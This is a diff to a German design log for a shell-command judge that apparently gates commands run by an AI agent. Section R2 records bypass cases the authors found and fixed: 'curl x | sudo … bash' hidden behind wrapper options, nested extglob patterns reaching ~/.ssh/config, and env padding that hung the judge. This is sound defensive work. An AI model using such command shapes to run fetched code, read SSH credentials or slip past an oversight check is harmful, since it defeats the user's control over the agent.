@@ -2266,3 +2266,20 @@ Geschrieben in einer eigenen Arbeitskopie, ohne `cargo` (Regel für Schreiber): 
 **Entscheidung:** Alle drei fragen (`dot_globs`, in den Skripten unentschieden), im Kern und in beiden Skripten gleich und in der gemeinsamen Liste: die lange Form, der Buchstabe `-4` (nur hinter `zsh`, `set`, `setopt`, `unsetopt` im selben Befehl, weil `curl -4` und `ping -4` etwas anderes meinen) und ein Wort, das auf `(…D…)` endet. Großzügig gelesen: `f(D)` in einem Text fragt auch.
 
 **Ungeprüft:** ob zsh das wirklich so liest. Ein Test mit zsh fehlt und braucht das Paket.
+
+### R2: Eine Regel für jede Grenze des Richters
+
+**Frage:** Wohin mit "nicht zu Ende gelesen"? Ein eigenes Feld in `Judgment` (Vorschlag des Befunds) oder eine Gefahr?
+
+**Entscheidung:** Eine Gefahr, und zwar die, die es für die Klammern schon gab (`Pattern::ManyBraces`, Wort `undecided`). Grund: Eine Gefahr fragt überall, wo ein Urteil gelesen wird (`run_command`, Text mit Tasten, Zeile vor Enter, prüfender Hook, Hook mit Sperrliste), ohne dass eine dieser Stellen ein neues Feld kennen muss; ein vergessenes Feld wäre wieder "nichts". `Judgment` bleibt, wie es ist. Der Name der Variante bleibt `ManyBraces` (die Seite "KI" und Tests nennen ihn); ihre Bedeutung ist jetzt "jenseits einer Grenze", die Sätze `danger.undecided` sagen das in beiden Sprachen.
+
+**Die Grenzen an einer Stelle:** `mimir_judge::limits::Limit` mit `bound()`. `crates/mimir-judge/tests/limits.rs` unterscheidet ohne Auffangzweig nach `Limit`; eine neue Grenze ohne Fall übersetzt nicht. Für jede Grenze: genau an ihr wird gelesen (kein Urteil), darüber gefragt.
+
+**Dabei gefunden (gleiche Klasse):**
+
+1. **Drei Wörter hinter einem Wrapper** (`WRAPPED_TRIES`): `curl x | sudo -u root -g wheel -p prompt -C 3 bash` galt nicht als "in eine Shell geleitet", weil die Shell das fünfte Wort ohne Bindestrich war. Und dieselbe Stelle hatte keine Grenze für die Arbeit: Für `x | env env env …` versuchte jeder Wrapper drei Wörter, jedes davon wieder drei. Bei sechzig `env` sind das mehr Schritte, als ein Rechner schafft; der Richter kam nicht zurück (im Hook: Frage nach drei Sekunden; im Kern: "ask late" nach einer Sekunde, aber der Faden rechnet weiter und hält einen Kern des Pi fest). Jetzt ein Durchgang von hinten, ohne Grenze und ohne Wiederholung.
+2. **Acht erweiterte Muster ineinander** (`MAX_EXTGLOB_DEPTH`): `~/.@(@(@(@(@(@(@(@(@(ssh)))))))))/config` wurde nach acht Durchgängen nicht weiter ausgeschrieben und galt dann als harmlos. Jetzt gefragt (`undecided`), im Kern und in beiden Skripten.
+3. **256 Wörter vor Enter** (`MAX_SHOWN_STARTS`): Eine Zeile mit mehr Wörtern wird gefragt wie zuvor (eine Zeile vor Enter fragt immer), jetzt aber mit der Warnung.
+4. **`ssh -i` jenseits der Schritte:** Die Ablehnung eines Schlüssels hinter `-i` hängt am Verfolgen der Befehle. Jenseits der Grenze sucht der Kern sie jetzt so, wie die Skripte es in jeder Länge tun (ein `ssh`-Programm, danach ein kurzes Optionswort mit `i`), damit Polsterung aus der Ablehnung keine Frage macht.
+
+**Nicht geändert:** Auf einem autonomen Host mit Sperrliste ist `undecided` ohne Antwortenden weiter keine Entscheidung (Spezifikation, "Was der prüfende Hook auf einem Host tut"). Das ist die Wahl des Nutzers für solche Hosts, keine Lücke des Richters.
